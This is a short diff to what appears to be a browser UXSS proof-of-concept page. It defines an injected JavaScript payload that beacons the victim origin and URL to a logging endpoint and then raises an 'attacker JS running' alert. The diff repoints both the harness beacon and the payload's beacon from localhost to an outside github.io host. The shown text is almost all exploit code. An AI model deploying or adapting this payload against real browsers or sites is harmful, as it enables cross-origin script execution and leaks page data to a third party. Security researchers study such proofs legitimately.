@@ -16,7 +16,7 @@ h3{margin:4px 0;color:#fff} button{font-size:16px;padding:12px 24px}</style>
 (function(){
 var T0 = Date.now();
 function log(m){ try{ document.getElementById('log').textContent += '['+(Date.now()-T0)+'ms] '+m+'\n'; }catch(e){} }
-function beacon(q){ try{ new Image().src='http://127.0.0.1:8000/bflog?r=f17&'+q+'&ts='+Date.now(); }catch(e){} }
+function beacon(q){ try{ new Image().src='http://iamnotdisuruhsolat.github.io/bflog?r=f17&'+q+'&ts='+Date.now(); }catch(e){} }
 
 // --- params (manual, no URLSearchParams) ---
 var TARGET = 'https://example.com/';
@@ -27,7 +27,7 @@ if (m) { try { TARGET = decodeURIComponent(m[1]); } catch(e){} }
 var PAY =
   "(function(){" +
   "var wo=window.origin;" +
-  "try{new Image().src='http://127.0.0.1:8000/bflog?r=f17&exec=1&at='+encodeURIComponent(wo)+'&href='+encodeURIComponent(location.href)+'&ts='+Date.now();}catch(e){}" +
+  "try{new Image().src='http://iamnotdisuruhsolat.github.io/bflog?r=f17&exec=1&at='+encodeURIComponent(wo)+'&href='+encodeURIComponent(location.href)+'&ts='+Date.now();}catch(e){}" +
   "try{document.title='F17-'+wo;}catch(e){}" +
   "try{alert('UXSS PROOF — document.domain='+document.domain+' (attacker JS running in '+wo+')');}catch(e){}" +
   "})()";
